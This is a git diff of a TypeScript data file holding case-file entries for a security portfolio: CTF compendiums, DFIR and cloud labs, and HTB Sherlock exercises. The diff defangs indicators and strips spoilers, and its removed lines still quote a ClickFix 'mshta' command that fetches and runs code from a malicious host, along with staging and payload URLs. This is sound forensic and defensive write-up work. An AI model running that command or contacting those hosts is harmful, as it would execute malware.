@@ -1,4 +1,4 @@
-import type { Domain } from './specializations';
+import type { Domain, Track } from './specializations';
 
 export interface Technique {
   attackId: string;
@@ -8,7 +8,14 @@ export interface Technique {
 export interface CaseFile {
   id: string;
   codename: string;
+  track: Track;
   domain: Domain;
+  domains: Domain[];
+  sourceLabel: string;
+  featured?: boolean;
+  listed?: boolean;
+  parentId?: string;
+  spoilerFree?: boolean;
   date: string;
   summary: string;
   role: string;
@@ -30,11 +37,15 @@ export const cases: CaseFile[] = [
   {
     id: 'cf-flareon13-compendium',
     codename: 'FLARE-On 13 — Master Technical Report (9/9 Challenges)',
+    track: 'ctf',
     domain: 'malware',
+    domains: ['malware', 'dfir'],
+    sourceLabel: 'CTF Compendium',
+    featured: true,
     date: '2026-12',
     summary:
       'Complete 151 KB reverse engineering and binary forensics compendium covering all 9 FLARE-On 13 challenges: FLAreCAPTCHA, GhostStream (WIM/ADS/IPC), FlareOn13.doc (6-layer polyglot), ToxicMiner (Unicorn/custom crypto), catthief (Rust + Huffman PCAP), Threat Invaders (.NET 9 CoreCLR JIT hook), FlareCalc (Authenticode/FSM/XTEA), crux (Go WASM + Pratt Primality Certificate), and NeonOutRun (Tauri 2 + rusty_v8 native hooks).',
-    role: 'Principal Reverse Engineer & Malware Analyst',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1027', name: 'Obfuscated Files or Information (Multi-Format Polyglot & Custom Crypto)' },
       { attackId: 'T1574', name: 'Runtime Hooking (.NET 9 CoreCLR JIT & rusty_v8 Native Prototypes)' },
@@ -91,18 +102,22 @@ Comprehensive 151 KB reverse engineering master report documenting all 9 solved 
 | 9 | **NeonOutRun** | Linux Hybrid RE | Tauri 2 + \`rusty_v8\` native prototype hooks bypassing JS decoy |`,
     outcomeMetric: '9/9 challenges solved · 151 KB master report · CoreCLR JIT, Go WASM & V8 native hooks',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on13/WRITEUP_MASTER.md', label: 'Master Report (151 KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on13/WRITEUP_MASTER/', label: 'Master Report (151 KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on13/solve_challenge9.py', label: 'solve_challenge9.py (NeonOutRun)' },
     ],
   },
   {
     id: 'cf-sat-invisible-tunnel',
     codename: 'SAT-TNI: Operation Invisible Tunnel — Linux Memory Forensics (LiME)',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'SAT-TNI Exercise',
+    featured: true,
     date: '2026-10',
     summary:
-      'Linux volatile memory forensics investigation (memdump.mem via LiME, Debian kernel 5.10.0-35-amd64) using Volatility 3. Uncovered root shell reconnaissance (PID 22714), kernel IP forwarding + iptables NAT masquerading, rogue dnsmasq DNS spoofing hijacking updates.cogwork-1.net to 192.168.211.8, and an ephemeral Docker Nginx reverse proxy (jm_proxy) forwarding supply-chain traffic to 13.62.49.86:7477.',
-    role: 'Lead Linux Memory Forensics Investigator',
+      'Linux volatile memory forensics investigation (memdump.mem via LiME, Debian kernel 5.10.0-35-amd64) using Volatility 3. Uncovered root shell reconnaissance (PID 22714), kernel IP forwarding + iptables NAT masquerading, rogue dnsmasq DNS spoofing hijacking updates[.]cogwork-1[.]net to 192[.]168[.]211[.]8, and an ephemeral Docker Nginx reverse proxy (jm_proxy) forwarding supply-chain traffic to 13[.]62[.]49[.]86:7477.',
+    role: 'DFIR Analyst (Exercise)',
     techniques: [
       { attackId: 'T1557', name: 'Adversary-in-the-Middle (DHCP & DNS Spoofing via dnsmasq)' },
       { attackId: 'T1195', name: 'Supply Chain Compromise (Update Domain Hijack)' },
@@ -125,15 +140,15 @@ Comprehensive 151 KB reverse engineering master report documenting all 9 solved 
     timeline: [
       { time: 'Phase 1', artefact: 'Volatility 3 banners.Banners', finding: 'Identified target OS kernel: Linux Debian 5.10.0-35-amd64 on SRNT-13 (10.129.242.175)' },
       { time: 'Phase 2', artefact: 'linux.pslist + linux.bash (PID 22714)', finding: 'Reconstructed root shell commands under user jm: apt install dnsmasq, custom /etc/dnsmasq.conf, and iptables NAT masquerading' },
-      { time: 'Phase 3', artefact: 'Memory Carving (dnsmasq.conf)', finding: 'Extracted rogue DNS redirect: address=/updates.cogwork-1.net/192.168.211.8 and malicious module metadata author=i-am-the@network.now' },
-      { time: 'Phase 4', artefact: 'Docker + Deleted /tmp/default.conf', finding: 'Recovered ephemeral container jm_proxy (nginx:alpine --network host) proxying updates.cogwork-1.net -> http://13.62.49.86:7477/ (Host: jm_supply)' },
+      { time: 'Phase 3', artefact: 'Memory Carving (dnsmasq.conf)', finding: 'Extracted rogue DNS redirect: address=/updates[.]cogwork-1[.]net/192[.]168[.]211[.]8 and malicious module metadata author=i-am-the@network[.]now' },
+      { time: 'Phase 4', artefact: 'Docker + Deleted /tmp/default.conf', finding: 'Recovered ephemeral container jm_proxy (nginx:alpine --network host) proxying updates[.]cogwork-1[.]net -> hxxp://13[.]62[.]49[.]86:7477/ (Host: jm_supply)' },
       { time: 'Phase 5', artefact: 'Raw Memory Offset 0xc24fc8f6', finding: 'Carved intercepted plaintext HTTP credential traffic transiting the attacker-enabled Linux IP forwarding / NAT tunnel' },
     ],
     iocs: [
-      'Target Kernel & Host: Linux 5.10.0-35-amd64 | SRNT-13 (10.129.242.175) | Victim WS Parallax-5-WS-3 (192.168.211.52)',
-      'Malicious Actor Artifacts: bash PID 22714 (user jm) | author=i-am-the@network.now | Docker container jm_proxy (nginx:alpine)',
-      'DNS Spoofing & Supply Chain Hijack: address=/updates.cogwork-1.net/192.168.211.8',
-      'Upstream Attacker Proxy: http://13.62.49.86:7477/ (proxy_set_header Host jm_supply)',
+      'Target Kernel & Host: Linux 5.10.0-35-amd64 | SRNT-13 (10[.]129[.]242[.]175) | Victim WS Parallax-5-WS-3 (192[.]168[.]211[.]52)',
+      'Malicious Actor Artifacts: bash PID 22714 (user jm) | author=i-am-the@network[.]now | Docker container jm_proxy (nginx:alpine)',
+      'DNS Spoofing & Supply Chain Hijack: address=/updates[.]cogwork-1[.]net/192[.]168[.]211[.]8',
+      'Upstream Attacker Proxy: hxxp://13[.]62[.]49[.]86:7477/ (proxy_set_header Host jm_supply)',
     ],
     recommendations: [
       'Enforce DHCP Snooping, Dynamic ARP Inspection, and DNSSEC / authenticated internal DNS resolvers to block rogue dnsmasq spoofing (D3-DNSTA).',
@@ -147,7 +162,7 @@ Analyzed a LiME Linux memory dump (\`memdump.mem\`, kernel \`5.10.0-35-amd64\`) 
 
 **Key Forensic Findings**
 - **Command Reconstruction (\`linux.bash\`, PID \`22714\`):** Attacker installed \`dnsmasq\`, enabled kernel IP forwarding with \`iptables\` NAT masquerading, and deployed a host-networked Docker container \`jm_proxy\` (\`nginx:alpine\`) before deleting \`/tmp/default.conf\`.
-- **Deleted Config Recovery (Kernel Page Cache):** Carved \`address=/updates.cogwork-1.net/192.168.211.8\` and Nginx \`proxy_pass http://13.62.49.86:7477/;\` with \`Host: jm_supply\`, proving active supply-chain update hijacking.
+- **Deleted Config Recovery (Kernel Page Cache):** Carved \`address=/updates[.]cogwork-1[.]net/192[.]168[.]211[.]8\` and Nginx \`proxy_pass hxxp://13[.]62[.]49[.]86:7477/;\` with \`Host: jm_supply\`, proving active supply-chain update hijacking.
 - **Intercepted Traffic:** Recovered intercepted HTTP credential packets directly from kernel memory at offset \`0xc24fc8f6\`.`,
     outcomeMetric: 'Full LiME RAM reconstruction · Deleted Nginx/dnsmasq configs carved · Supply chain MITM proven',
     links: [
@@ -157,11 +172,14 @@ Analyzed a LiME Linux memory dump (\`memdump.mem\`, kernel \`5.10.0-35-amd64\`) 
   {
     id: 'cf-cyberfrontier-2026',
     codename: 'CyberFrontier / Tugu Muda CTF 2026 — 18-Challenge Compendium',
+    track: 'ctf',
     domain: 'dfir',
+    domains: ['dfir', 'malware'],
+    sourceLabel: 'CTF Compendium',
     date: '2026-10',
     summary:
       'Team Deduction full 18-challenge writeup compendium for CyberFrontier / Tugu Muda CTF 2026 spanning Digital Forensics (kota-lama, sam-poo-kong, tugu-muda), Network Forensics (simpang-lima, stasiun-tawang), Reverse Engineering (gereja-blenduk, tanjung-mas), Web Exploitation (balaikota SQLi+IDOR, pasar-johar sourcemap+JWT+SSTI, lawang-sewu), Cryptography (bandeng-presto, lumpia), OSINT (5 solves), and Misc.',
-    role: 'DFIR, Network & Web/RE Analyst (Team Deduction)',
+    role: 'DFIR & RE Contributor (Team Deduction)',
     techniques: [
       { attackId: 'T1190', name: 'Exploit Public-Facing Application (SQLi, JWT Forgery, SSTI)' },
       { attackId: 'T1040', name: 'Network Forensics & Protocol Reconstruction (Simpang Lima, Stasiun Tawang)' },
@@ -210,18 +228,22 @@ Consolidated technical walkthroughs for **18 challenges** solved by **Team Deduc
 Download the complete merged Markdown compendium or compiled PDF below.`,
     outcomeMetric: '18 challenges documented · 5 Forensics/Network + 4 RE/Crypto + 3 Web + 6 OSINT/Misc',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/cyberfrontier-2026/WRITEUP_COMPENDIUM.md', label: 'Master Compendium (Markdown)' },
+      { kind: 'writeup', url: '/porto-BT/docs/cyberfrontier-2026/WRITEUP_COMPENDIUM/', label: 'Master Compendium' },
       { kind: 'writeup', url: '/porto-BT/writeups/cyberfrontier-2026/Writeup_Deduction.pdf', label: 'Compiled Report (PDF)' },
     ],
   },
   {
     id: 'cf-gcp-cloud-sec-lab',
     codename: 'GCP Cloud Security Lab — Auto-IR Disk Forensics & CSPM Remediation',
+    track: 'labs',
     domain: 'cloud',
+    domains: ['cloud', 'dfir', 'detection'],
+    sourceLabel: 'Cloud Security Lab',
+    featured: true,
     date: '2026-10',
     summary:
-      'End-to-end Google Cloud security engineering and DFIR lab (Attack -> Log -> Detection -> Auto-IR -> CSPM Remediation). Investigated Compute Engine snapshot snap-forensic-vm-target following IAP SSH compromise, SSRF Metadata API OAuth token theft (169.254.169.254), Secret Manager key exfiltration, systemd C2 persistence (198.51.100.88:4444), and remediated Terraform posture (-72.7% Checkov failures).',
-    role: 'Cloud Security & DFIR Engineer',
+      'End-to-end Google Cloud security engineering and DFIR lab (Attack -> Log -> Detection -> Auto-IR -> CSPM Remediation). Investigated Compute Engine snapshot snap-forensic-vm-target following IAP SSH compromise, SSRF Metadata API OAuth token theft (169[.]254[.]169[.]254), Secret Manager key exfiltration, systemd C2 persistence (198[.]51[.]100[.]88:4444), and remediated Terraform posture (-72.7% Checkov failures).',
+    role: 'Cloud Security & DFIR Engineer (Lab)',
     techniques: [
       { attackId: 'T1552.005', name: 'Cloud Instance Metadata API (SSRF Metadata-Flavor Header)' },
       { attackId: 'T1555', name: 'Credentials from Password Stores (GCP Secret Manager Exfil)' },
@@ -270,19 +292,23 @@ Integrated cloud detection, automated incident response, disk snapshot forensics
 - **CSPM Remediation Delta (Checkov v3.3.29):** Hardened Terraform reduced failed controls from **11 to 3 (-72.7%)** and increased passing CIS checks from **20 to 32 (+60%)**.`,
     outcomeMetric: 'ISO 27037 GCP snapshot forensics · Auto-IR PB-A validated · Checkov CSPM failures -72.7%',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/gcp-security-lab/FORENSIC_INVESTIGATION_REPORT.md', label: 'Forensic Investigation Report' },
-      { kind: 'writeup', url: '/porto-BT/writeups/gcp-security-lab/delta_report.md', label: 'CSPM Delta Report' },
-      { kind: 'writeup', url: '/porto-BT/writeups/gcp-security-lab/PORTFOLIO_MASTER_GUIDE.md', label: 'Architecture Master Guide' },
+      { kind: 'writeup', url: '/porto-BT/docs/gcp-security-lab/FORENSIC_INVESTIGATION_REPORT/', label: 'Forensic Investigation Report' },
+      { kind: 'writeup', url: '/porto-BT/docs/gcp-security-lab/delta_report/', label: 'CSPM Delta Report' },
+      { kind: 'writeup', url: '/porto-BT/docs/gcp-security-lab/PORTFOLIO_MASTER_GUIDE/', label: 'Architecture Master Guide' },
     ],
   },
   {
     id: 'cf-maldev-midnight-eclipse',
     codename: 'Operation Midnight Eclipse V3 — 8-Layer Obfuscation & CTRL Detection Playbook',
+    track: 'labs',
     domain: 'detection',
+    domains: ['detection', 'malware'],
+    sourceLabel: 'Purple Team Lab',
+    featured: true,
     date: '2026-10',
     summary:
       'Purple-team malware obfuscation and blue-team detection engineering lab. Built an 8-layer hardened ransomware simulation (Operation Midnight Eclipse V3) in an isolated lab to stress-test static/dynamic signatures and authored the consolidated CTRL Toolkit Detection Playbook with behavioral telemetry, IOCs, and defensive hunting strategies.',
-    role: 'Purple Team & Detection Engineer',
+    role: 'Purple Team & Detection Engineer (Lab)',
     techniques: [
       { attackId: 'T1027', name: 'Obfuscated Files or Information (8-Layer Hardening Lab)' },
       { attackId: 'T1486', name: 'Data Encrypted for Impact (Controlled Ransomware Emulation)' },
@@ -320,84 +346,84 @@ Integrated cloud detection, automated incident response, disk snapshot forensics
 Purple-team engineering study pairing an **8-layer hardened ransomware simulation** (\`LAB_WRITEUP.md\`) with a consolidated **Blue Team Detection Playbook** (\`DETECTION_PLAYBOOK.md\`) to demonstrate why static signatures fail against layered obfuscation and how behavioral telemetry closes the gap.`,
     outcomeMetric: '8-layer obfuscation stress test · Consolidated Blue Team detection playbook',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/midnight-eclipse-v3/LAB_WRITEUP.md', label: 'Midnight Eclipse V3 Lab Writeup' },
-      { kind: 'writeup', url: '/porto-BT/writeups/midnight-eclipse-v3/DETECTION_PLAYBOOK.md', label: 'CTRL Detection Playbook' },
+      { kind: 'writeup', url: '/porto-BT/docs/midnight-eclipse-v3/LAB_WRITEUP/', label: 'Midnight Eclipse V3 Lab Writeup' },
+      { kind: 'writeup', url: '/porto-BT/docs/midnight-eclipse-v3/DETECTION_PLAYBOOK/', label: 'CTRL Detection Playbook' },
     ],
   },
   {
     id: 'cf-sherlock-chameleon',
-    codename: 'Sherlock: Chameleon — ClearShort EtherHiding & ClickFix Chain',
+    codename: 'Sherlock: Chameleon — EtherHiding & ClickFix Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir', 'malware'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    featured: true,
+    spoilerFree: true,
     date: '2026-12',
     summary:
-      'Web3-backed initial access & Windows KAPE triage forensics (HTB Sherlock #1938, 9/9 tasks). Traced a compromised WordPress page (tienglao.com) running UNC5142 ClearShort over BNB Smart Chain Testnet EtherHiding contracts, reconstructed ClickFix Win+R mshta execution via RunMRU/Prefetch/WebCache, and dissected a 4-stage fileless PowerShell to Fiber shellcode loader.',
-    role: 'Lead DFIR & Threat Intelligence Analyst',
+      'Spoiler-free DFIR methodology walkthrough for a Web3-backed initial access & Windows KAPE triage exercise. Covers tracing compromised CMS injection, read-only smart-contract inspection via JSON-RPC eth_call, ClickFix Win+R artifact correlation (RunMRU/Prefetch/WebCache), and multi-stage fileless PowerShell telemetry.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
-      { attackId: 'T1189', name: 'Drive-by Compromise (WordPress ClearShort)' },
-      { attackId: 'T1102', name: 'Web Service: EtherHiding (BSC Smart Contracts)' },
+      { attackId: 'T1189', name: 'Drive-by Compromise (CMS Script Injection)' },
+      { attackId: 'T1102', name: 'Web Service: Blockchain-Hosted Staging (EtherHiding)' },
       { attackId: 'T1204.004', name: 'User Execution: Malicious Copy and Paste (ClickFix)' },
       { attackId: 'T1218.005', name: 'System Binary Proxy Execution: Mshta' },
-      { attackId: 'T1059.001', name: 'PowerShell Fileless IEX & Fiber Shellcode Injection' },
+      { attackId: 'T1059.001', name: 'PowerShell Fileless IEX & In-Memory Shellcode' },
     ],
     scope: {
       summary:
-        'Target: SOC L2/L3, Incident Responders, CTI Analysts. Scope: KAPE triage VHDX (WIN-SQGD1B17I85: NTUSER.DAT RunMRU, Edge History, WebCacheV01.dat, Prefetch, Windows PowerShell & PowerShell Operational EVTX) and compromised webpage capture (Web Data/Site.html). No live connections made to attacker C2 domains; public BSC Testnet state inspected strictly read-only via eth_call. All timestamps UTC.',
+        'Spoiler-Free Methodology Summary (HTB Sherlock Policy): Exact task answers, target hostnames, malicious URLs, smart-contract addresses, file hashes, and timestamps are intentionally withheld. Focuses on artifact triage workflow across KAPE VHDX hives, browser history, Prefetch, and PowerShell EVTX.',
       tools: [
         { tool: 'dissect.target + Chainsaw + python-registry', purpose: 'Extract and parse VHDX EVTX (EID 400/403/4104), NTUSER.DAT RunMRU, Prefetch, and WinINet WebCacheV01.dat' },
-        { tool: 'Python + Node.js VM (Offline)', purpose: 'Deobfuscate Site.html ClearShort data-URI script, decode $kkzik hex-sub PowerShell, and reassemble 450-chunk XOR script' },
-        { tool: 'BSC Testnet Read-Only JSON-RPC (eth_call)', purpose: 'Query smart contracts 0xA1decFB7... and 0x46790e2A... via selector 0x6d4ce63c (get())' },
+        { tool: 'Python + Offline JS Sandbox', purpose: 'Safely decode multi-layer data-URI downloaders, substitution-encoded PowerShell, and chunked XOR loaders offline' },
+        { tool: 'Read-Only Blockchain JSON-RPC (eth_call)', purpose: 'Inspect on-chain contract getter state without submitting transactions or touching live C2 servers' },
       ],
     },
     glossary: [
-      { term: 'EtherHiding', definition: 'Abuse of public blockchain smart contracts (BNB Smart Chain / Testnet) as immutable, takedown-resistant payload storage queried via eth_call' },
-      { term: 'ClearShort', definition: 'UNC5142 multi-stage JavaScript downloader framework (successor to ClearFake) delivering OS-aware ClickFix lures' },
-      { term: 'ClickFix (T1204.004)', definition: 'Fake CAPTCHA/verification overlay copying a malicious command to the clipboard and coaching the victim to run Win+R -> Ctrl+V -> Enter' },
-      { term: 'Function Selector 0x6d4ce63c', definition: 'First 4 bytes of keccak256("get()") passed in eth_call data field to retrieve on-chain payload strings without gas' },
+      { term: 'EtherHiding', definition: 'Abuse of public blockchain smart contracts as immutable payload staging queried via read-only eth_call RPC requests' },
+      { term: 'ClearShort / ClearFake', definition: 'Multi-stage JavaScript injection framework delivering OS-aware fake verification / ClickFix lures' },
+      { term: 'ClickFix (T1204.004)', definition: 'Social-engineering overlay coaching users to paste a clipboard command into the Windows Run dialog (Win+R)' },
     ],
     timeline: [
-      { time: '11:26:32', artefact: 'Edge History SQLite + Site.html', finding: 'Victim visited compromised WordPress site https://tienglao.com/ loading ClearShort loader -> BSC Testnet eth_call(0x6d4ce63c) to 0xA1decFB7... -> Windows contract 0x46790e2A...' },
-      { time: '11:26:48', artefact: 'NTUSER.DAT RunMRU + MSHTA Prefetch + WebCache', finding: 'ClickFix Win+R execution: mshta https://shine.mintspr1ng.ru/zrdsnmxc\\1 (RunMRU .085Z, Prefetch .131Z, TLS cert mintspr1ng.ru)' },
-      { time: '11:26:53', artefact: 'Windows PowerShell EID 400 (PID 1636)', finding: 'mshta spawned encoded PowerShell ($kkzik hex-substitution loader) decoding into Stage-4 launcher' },
-      { time: '11:26:54', artefact: 'PowerShell Operational EID 4104 Rec 69 (PID 2580)', finding: 'In-memory IEX launcher ($ΔPSHX) spawned hidden 32-bit SysWOW64\\powershell.exe (PID 6040)' },
-      { time: '11:26:55', artefact: 'PowerShell Operational EID 4104 Rec 73 (PID 6040)', finding: 'Net.WebClient.DownloadString + Invoke-Expression fetched https://XTcCOyZ.ic0n1cvalley.com/wflagging' },
-      { time: '11:27:29', artefact: 'PowerShell Operational EID 4104 Rec 74–523', finding: 'Executed 6.85 MB (450-chunk) XOR-obfuscated decoder script in memory' },
-      { time: '11:27:30', artefact: 'PowerShell Operational EID 4104 Rec 524 + WinPS 403', finding: '5,698-byte Fiber shellcode loader targeted MediaFire .bin payload (VirtualAlloc/VirtualProtect/SwitchToFiber); engine stopped .647Z' },
+      { time: 'Stage 1', artefact: 'Browser History SQLite + HTML Capture', finding: 'Correlated initial compromised CMS page visit with inline Base64 data-URI script staging' },
+      { time: 'Stage 2', artefact: 'Read-Only JSON-RPC eth_call', finding: 'Decoded smart-contract call selector routing Windows targets toward the ClickFix payload URL' },
+      { time: 'Stage 3', artefact: 'NTUSER.DAT RunMRU + Prefetch + WebCache', finding: 'Confirmed manual Win+R proxy execution (mshta) across Registry MRU, Prefetch timestamps, and WinINet cache' },
+      { time: 'Stage 4', artefact: 'PowerShell EVTX (EID 400 / 403 / 4104)', finding: 'Reconstructed multi-stage in-memory PowerShell decoding leading to Fiber-based shellcode execution' },
     ],
     iocs: [
-      'Compromised Site & Actor: https://tienglao.com/ | UNC5142 | ClearShort + EtherHiding',
-      'BSC Testnet Contracts: 0xA1decFB75C8C0CA28C10517ce56B710baf727d2e (Stage-1) | 0x46790e2Ac7F3CA5a7D1bfCe312d11E91d23383Ff (Windows Stage-2) | Selector 0x6d4ce63c (eth_call)',
-      'ClickFix Command (RunMRU): mshta https://shine.mintspr1ng.ru/zrdsnmxc\\1',
-      'Malicious Staging URLs: https://XTcCOyZ.ic0n1cvalley.com/wflagging | https://www.mediafire.com/file_premium/w61ajymfpwwnvk2/638990128414486547.bin/file',
-      'Host & Evidence SHA-256: WIN-SQGD1B17I85 | Archive 215ebbaeea8965f0d3702a2d79f2fa9eeca93a45445c6d219943a7e0929a9c13',
+      'Spoiler-Free Notice: Specific HTB Sherlock URLs, smart-contract addresses, hostnames, hashes, and timestamps are redacted to prevent spoilers.',
+      'Key Artifact Classes: Browser SQLite History · NTUSER.DAT RunMRU · Prefetch · WebCacheV01.dat · PowerShell EID 400/403/4104',
     ],
     recommendations: [
       'Block mshta.exe via WDAC/AppLocker and disable the Win+R Run dialog (NoRun GPO) for standard users to neutralize ClickFix (D3-EAL).',
-      'Enforce PowerShell Constrained Language Mode (CLM) and SIEM alerting on SysWOW64\\powershell.exe, -enc, Net.WebClient, and Fiber API delegates in EID 4104 (D3-PSA / D3-SFA).',
-      'Monitor or block browser-originating JSON-RPC eth_call traffic to public blockchain RPC endpoints (bnbchain.org:8545 / binance.org:8545) at the Secure Web Gateway (D3-OTF).',
-      'Deploy strict Content Security Policy (CSP) disallowing data: script URIs and FIM on CMS themes/plugins to detect single-tag ClearShort injections (D3-FIM).',
+      'Enforce PowerShell Constrained Language Mode (CLM) and SIEM alerting on SysWOW64\\powershell.exe, -enc, Net.WebClient, and suspicious EID 4104 script blocks (D3-PSA / D3-SFA).',
+      'Monitor or restrict browser-originating JSON-RPC eth_call traffic to public blockchain RPC endpoints at the Secure Web Gateway (D3-OTF).',
+      'Deploy strict Content Security Policy (CSP) disallowing data: script URIs and FIM on CMS themes/plugins to detect script injections (D3-FIM).',
     ],
-    writeup: `### HTB Sherlock: Chameleon (ID: 1938 — Medium) — 9/9 Tasks Verified
+    writeup: `### HTB Sherlock: Chameleon — Spoiler-Free DFIR Methodology
 
-**Executive Summary**
-On \`2025-11-22 11:26:32 UTC\`, \`Administrator\` on \`WIN-SQGD1B17I85\` visited compromised WordPress site \`https://tienglao.com/\`, triggering **UNC5142**'s **ClearShort** multi-stage downloader over **EtherHiding** on BNB Smart Chain Testnet.
+> **HTB Sherlock Policy:** To avoid spoiling active or retired lab challenges, all direct task answers, exact URLs, smart-contract addresses, hostnames, hashes, and challenge timestamps are omitted.
 
-**Blockchain & ClickFix Chain**
-- **On-Chain Staging:** Injected Base64 data-URI script in \`Site.html\` invoked \`eth_call\` with selector \`0x6d4ce63c\` (\`get()\`) against Stage-1 contract \`0xA1decFB75C8C0CA28C10517ce56B710baf727d2e\`, routing Windows victims to Stage-2 ClickFix contract \`0x46790e2Ac7F3CA5a7D1bfCe312d11E91d23383Ff\`.
-- **Host Execution:** Victim pasted \`mshta https://shine.mintspr1ng.ru/zrdsnmxc\` into \`Win+R\` (\`RunMRU\` \`11:26:48 UTC\`, cross-validated via \`MSHTA.EXE\` Prefetch and WinINet \`WebCacheV01.dat\`), launching a 4-stage fileless PowerShell chain (\`11:26:53\` -> \`11:26:54 UTC\` in-memory IEX -> \`https://XTcCOyZ.ic0n1cvalley.com/wflagging\` -> 450-chunk XOR script -> Fiber shellcode loader).`,
-    outcomeMetric: '9/9 tasks verified · ClearShort/EtherHiding contracts decoded · Full ClickFix-to-Fiber PS chain',
+**Analytical Workflow**
+1. **Browser & Web Staging Triage:** Correlated Chromium History SQLite with the captured page HTML to isolate the injected data-URI loader and inspect its read-only \`eth_call\` blockchain staging pattern safely offline.
+2. **User-Assisted Execution Verification:** Cross-referenced \`NTUSER.DAT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\` against Windows Prefetch and WinINet \`WebCacheV01.dat\` to prove manual \`Win+R\` ClickFix execution.
+3. **Fileless PowerShell Reconstruction:** Ordered \`Windows PowerShell\` (\`EID 400/403\`) and \`PowerShell/Operational\` (\`EID 4104\`) script blocks chronologically to trace substitution decoding, chunked XOR reassembly, and in-memory Fiber shellcode invocation.`,
+    outcomeMetric: 'Spoiler-free methodology · 4 artifact layers correlated (Browser, Registry, Prefetch, EVTX)',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/sherlock-chameleon/WRITEUP_MASTER.md', label: 'Master Playbook' },
-      { kind: 'repo', url: '/porto-BT/writeups/sherlock-chameleon/deobfuscate_etherhiding.py', label: 'deobfuscate_etherhiding.py' },
+      { kind: 'writeup', url: '/porto-BT/docs/sherlock-chameleon/WRITEUP_MASTER/', label: 'Methodology Brief (Spoiler-Free)' },
     ],
   },
   {
     id: 'cf-tryhards-ctf-2026',
-    codename: 'TryHards CTF 2026 — Master Compendium (14 Solves / 3,402 pts)',
+    codename: 'TryHards CTF 2026 — Master Compendium (14 Solves · 3402 pts)',
+    track: 'ctf',
     domain: 'malware',
+    domains: ['malware', 'dfir'],
+    sourceLabel: 'CTF Compendium',
     date: '2026-11',
     summary:
       'Full 14/22 competition writeup compendium (Team Deduction · 3,402 points) across Reverse Engineering, Forensics, Binary Exploitation, Cryptography, Web, Misc, and OSINT. Highlights include defeating 1,161-segment anti-decompiler ELF & tampered UPX (flagchecker, 500 pts), 10-architecture polyglot shellcode in 2,080 bytes (Archseng, 500 pts), LLVM parser exploitation (belalang, 492 pts), tropical semiring forgery (464 pts), WebAssembly RE (Night Fare), and PCAP/PDF forensics (Kept Inside).',
-    role: 'Reverse Engineer & DFIR/CTF Lead (Team Deduction)',
+    role: 'DFIR & RE Contributor (Team Deduction)',
     techniques: [
       { attackId: 'T1027.002', name: 'Software Packing (Tampered UPX & 1,161-Segment Anti-RE ELF)' },
       { attackId: 'T1059', name: 'Multi-Architecture Polyglot Shellcoding (10 ISAs)' },
@@ -461,86 +487,82 @@ Team **Deduction** (\`unam3d_\`) solved **14 of 22 challenges** totaling **3,402
 Download the complete 1,150-line technical walkthrough (with full code snippets and solver logic) in Markdown or PDF under **Artifacts & Reproducibility** below.`,
     outcomeMetric: '14/22 solves · 3,402 pts · Two 500-pt RE/Polyglot solves + PCAP Forensics',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/tryhards-ctf-2026/WRITEUP_TRYHARDS_COMPETITION.md', label: 'Master Compendium (Markdown)' },
+      { kind: 'writeup', url: '/porto-BT/docs/tryhards-ctf-2026/WRITEUP_TRYHARDS_COMPETITION/', label: 'Master Compendium' },
       { kind: 'writeup', url: '/porto-BT/writeups/tryhards-ctf-2026/WRITEUP_TRYHARDS_COMPETITION.pdf', label: 'Competition Report (PDF)' },
     ],
   },
   {
     id: 'cf-sherlock-broken-tab',
-    codename: 'Sherlock: Broken Tab — CVE-2026-2441 Crash & Mythic C2 Extension',
+    codename: 'Sherlock: Broken Tab — Browser Crash & Extension C2 Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir', 'malware'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2026-12',
     summary:
-      'Browser crash forensics & malware RE (HTB Sherlock #1966, 13/13 tasks). Dissected Chrome 144.0.7559.133 Crashpad minidump via x64 .pdata unwinding to trace CVE-2026-2441 (CSSFontFeatureValuesMap UAF in blink::String::operator=+0x18), deobfuscated the malicious Course-Downloader extension, and decrypted Mythic WebSocket AES-256-CBC traffic to recover exfiltrated payment data.',
-    role: 'Lead DFIR & Browser Forensics Analyst',
+      'Spoiler-free browser forensics & malware RE methodology walkthrough. Covers Crashpad minidump (.dmp) x64 .pdata stack unwinding, correlating Sysmon file/process telemetry with browser history, auditing Manifest V3 extensions & Native Messaging Hosts, and analyzing symmetric WebSocket C2 envelopes.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
-      { attackId: 'T1189', name: 'Drive-by Compromise (CVE-2026-2441)' },
+      { attackId: 'T1189', name: 'Drive-by Compromise (Browser Renderer Crash)' },
       { attackId: 'T1176', name: 'Browser Extensions (Manifest V3 + Native Host)' },
-      { attackId: 'T1539', name: 'Steal Web Session Cookie (dump_cookies)' },
+      { attackId: 'T1539', name: 'Steal Web Session Cookie' },
       { attackId: 'T1573.001', name: 'Encrypted Channel: AES-256-CBC WebSocket C2' },
     ],
     scope: {
       summary:
-        'Target: SOC L2/L3, Browser & Malware Forensics Analysts. Scope: Chrome Portable 144.0.7559.133 profile (History SQLite, Crashpad .dmp, chrome.dll, Manifest V3 extension mgalffcjmefjcdknieemjkkjdadillhh), Incident-Sysmon.evtx, and incident.pcap. All timestamps UTC; all crash frames and C2 payloads cross-validated across binary disassembly, EVTX, and PCAP.',
+        'Spoiler-Free Methodology Summary (HTB Sherlock Policy): Exact task answers, target URLs, extension IDs, crash instruction offsets, encryption keys, timestamps, and exfiltrated data are intentionally omitted. Documents the forensic workflow across Crashpad minidumps, Chrome SQLite, Sysmon EVTX, and PCAP.',
       tools: [
-        { tool: 'Python MDMP + .pdata Unwinder / objdump', purpose: 'Parse Crashpad minidump exception record, registers, and x64 call stack in chrome.dll' },
